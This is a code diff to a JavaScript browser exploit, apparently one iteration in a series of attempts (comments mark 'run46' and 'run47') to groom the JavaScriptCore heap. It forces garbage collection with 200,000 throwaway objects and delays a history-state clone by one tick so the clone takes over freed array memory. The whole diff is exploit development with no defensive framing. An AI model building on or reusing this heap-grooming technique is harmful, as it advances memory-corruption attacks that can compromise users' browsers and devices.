@@ -1300,7 +1300,7 @@ function runGroomAndLoad() {
 
     const channel2 = new MessageChannel();
     channel2.port2.onmessage = function () {
-      // run46: zero freed holes' .length, then clone immediately — no kick.
+      // run47: zero freed holes' .length, then GC-pressure + tick before clone.
       // Seps/guard (indices 1,3,5) stay alive via keepAlive.
       try {
         if (holes[0]) holes[0].length = 0;
@@ -1311,19 +1311,28 @@ function runGroomAndLoad() {
       } catch (_) {}
       outerGraph = null;
       fillerGraph = null;
-      // run46: no kick — clone butterfly gets first access to freed finalHole space.
-      // kick arrays (JSValue Gigacage) were taking the freed slot before the clone could.
+      // run47: .length=0 does NOT synchronously release butterfly to allocator (run46 proved).
+      // GC is required. Pressure via plain {} objects → JSCell pool, NOT JSValue Gigacage.
+      // This triggers a JSC GC cycle that also collects the freed hole JSArrays,
+      // freeing their butterflies to the bmalloc large-object freelist.
+      // setTimeout(0) gives GC one event-loop tick to complete before the clone.
       try {
-        loadHistoryCritical();
-        try { history.replaceState(null, ""); } catch (_) {}
-      } catch (error) {
-        try { clearPredecessor(); } catch {}
-        retrySafe = true;
-        compositionError = error;
-        compositionState = -1;
-      }
-      reportComposition();
-      return; // prevent fall-through to outer reportComposition()
+        const _press = new Array(200000);
+        for (let _pi = 0; _pi < 200000; _pi++) _press[_pi] = {};
+        _press.length = 0;
+      } catch (_) {}
+      setTimeout(function () {
+        try {
+          loadHistoryCritical();
+          try { history.replaceState(null, ""); } catch (_) {}
+        } catch (error) {
+          try { clearPredecessor(); } catch {}
+          retrySafe = true;
+          compositionError = error;
+          compositionState = -1;
+        }
+        reportComposition();
+      }, 0);
     };
     channel2.port1.postMessage(0); // no transferables — just trigger async delivery
     channel2.port1.close();
